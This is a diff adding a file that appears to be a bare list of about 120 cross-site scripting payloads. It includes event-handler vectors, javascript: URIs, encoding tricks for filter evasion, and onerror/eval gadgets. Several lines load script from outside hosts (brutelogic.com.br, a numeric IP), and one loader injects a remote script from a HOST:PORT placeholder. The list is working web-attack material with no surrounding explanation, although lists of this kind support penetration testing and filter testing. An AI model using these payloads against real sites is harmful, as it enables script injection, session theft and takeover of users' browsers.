@@ -1,0 +1,120 @@
+%3Cx onxxx=alert(1)
+<%78 onxxx=1
+<a href=javascript:alert(1)>click
+'-alert(1)-'
+'-alert(1)//
+\'-alert(1)//
+*/alert(1)">'onload="/*<svg/1='
+`-alert(1)">'onload="`<svg/1='
+*/alert(1)</script><script>/*
+'>alert(1)</script><script/1='
+<audio src onloadstart=alert(1)>
+"autofocus/onfocus=alert(1)//
+<base href=//0>
+<body onfocus=alert(1)>
+<body onhashchange=alert(1)><a href=#x>click this!#x
+<body onhelp=alert(1)>press F1! (MSIE)
+<body onload=alert(1)>
+<body onorientationchange=alert(1)>
+<body onpageshow=alert(1)>
+<body onresize=alert(1)>press F12!
+<body onscroll=alert(1)><br><br><br><br>
+<body style=overflow:auto;height:1000px onscroll=alert(1) id=x>#x
+<br><br><br><br><br><br><br><br><br><br>
+<br><br><br><br><br><br><x id=x>#x
+<embed src=javascript:alert(1)>
+<form action=javascript:alert(1)><input type=submit>
+<form><button formaction=javascript:alert(1)>click
+<form><input formaction=javascript:alert(1) type=image src=SOURCE>
+<form><input formaction=javascript:alert(1) type=image value=click>
+<form><input formaction=javascript:alert(1) type=submit value=click>
+<form onsubmit=alert(1)><input type=submit>
+GIF89a/*<svg/onload=alert(1)>*/=alert(document.domain)//;
+<html ontouchcancel=alert(1)>
+<html ontouchend=alert(1)>
+<html ontouchmove=alert(1)>
+<html ontouchstart=alert(1)>
+<http://onxxx%3D1/
+<iframe srcdoc=<svg/o&#x6Eload&equals;alert&lpar;1)&gt;>
+<iframe src=javascript:alert(1)>
+"><img src=1 onerror=alert(1)>.gif
+<Img Src=javascript:alert(1) OnError=location=src><script>onerror=alert;throw 1337</script>
+<input autofocus onblur=alert(1)>
+<isindex action=javascript:alert(1) type=submit value=click>
+<isindex formaction=javascript:alert(1) type=submit value=click>
+<keygen autofocus onfocus=alert(1)>
+"><link rel=import href=data:text/html&comma;&lt;script&gt;alert(1)&lt;&sol;script&gt;
+<link rel=import href="data:text/html&comma;&lt;script&gt;alert(1)&lt;&sol;script&gt;
+<marquee loop=1 width=0 onfinish=alert(1)>
+<marquee onstart=alert(1)>
+<math><brute href=javascript:alert(1)>click
+<math><brute xlink:href=javascript:alert(1)>click
+<menu id=x contextmenu=x onshow=alert(1)>right click me!
+<object data=javascript:alert(1)>
+'onload=alert(1)><svg/1='
+"onmouseover=alert(1)//
+<script>alert(1)//
+<script>alert(1)<!–
+<script>alert(1)</script>
+*/</script>'>alert(1)/*<script/1='
+<script>{onerror=alert}throw 1337</script>
+<script>{onerror=eval}throw'=alert\x281337\x29'</script>
+<script>{onerror=eval}throw{lineNumber:1,columnNumber:1,fileName:1,message:'alert\x281\x29'}</script>
+<script>{onerror=prompt}throw{lineNumber:1,columnNumber:1,fileName:'second argument',message:'first argument'}</script>
+<script src=//3334957647/1>
+<script src=//brutelogic.com.br/1.js>
+"><script src=//brutelogic.com.br&sol;1.js&num;
+<script src="//brutelogic.com.br&sol;1.js&num;
+"><script src=data:&comma;alert(1)//
+<script src="data:&comma;alert(1)//
+<script/src="data:&comma;eval(atob(location.hash.slice(1)))//#alert(1)
+<script src=javascript:alert(1)>
+</script><svg onload=alert(1)>
+<script>throw/a/,Uncaught=1,g=alert,a=URL+0,onerror=eval,/1/g+a[12]+[1337]+a[13]</script>
+<script>throw onerror=alert,'some string',123,'haha'</script>
+<script>TypeError.prototype.name ='=/',0[onerror=eval]['/-alert(1)//']</script>
+<select onchange=alert(1)><option>1<option>2
+<svg><a xmlns:xlink=http://www.w3.org/1999/xlink xlink:href=?><circle r=400 /><animate attributeName=xlink:href begin=0 from=javascript:alert(1) to=&>
+"><svg onload=alert(1)//
+<svg onload=alert(1)>
+<svg onload=setInterval(function(){with(document)body.appendChild(createElement('script')).src='//HOST:PORT'},0)>
+<svg><script xlink:href=data:,alert(1) />
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+<video onloadstart=alert(1)><source>
+<x%09onxxx=1
+<x%0Aonxxx=1
+<x%0Conxxx=1
+<x%0Donxxx=1
+<x 1="1"onxxx=1
+<x 1='1'onxxx=1
+<x 1=">" onxxx=1
+<x%2Fonxxx=1
+<x %6Fnxxx=1
+<x contenteditable onblur=alert(1)>lose focus!
+<x contenteditable onfocus=alert(1)>focus this!
+<x contenteditable oninput=alert(1)>input here!
+<x contenteditable onkeydown=alert(1)>press any key!
+<x contenteditable onkeypress=alert(1)>press any key!
+<x contenteditable onkeyup=alert(1)>press any key!
+<x contenteditable onpaste=alert(1)>paste here!
+<x o%6Exxx=1
+<x on%78xx=1
+<x onclick=alert(1)>click this!
+<x oncontextmenu=alert(1)>right click this!
+<x oncopy=alert(1)>copy this!
+<x oncut=alert(1)>copy this!
+<x ondblclick=alert(1)>double click this!
+<x ondrag=alert(1)>drag this!
+<x onmousedown=alert(1)>click this!
+<x onmousemove=alert(1)>hover this!
+<x onmouseout=alert(1)>hover this!
+<x onmouseover=alert(1)>hover this!
+<x onmouseup=alert(1)>click this!
+<x </onxxx=1
+<x/onxxx=1
+<x OnXxx=1
+<X onxxx=1
+<X OnXxx=1
+<x onxxx=1 onxxx=1
+<x onxxx%3D1
+<x onxxx=alert(1) 1='
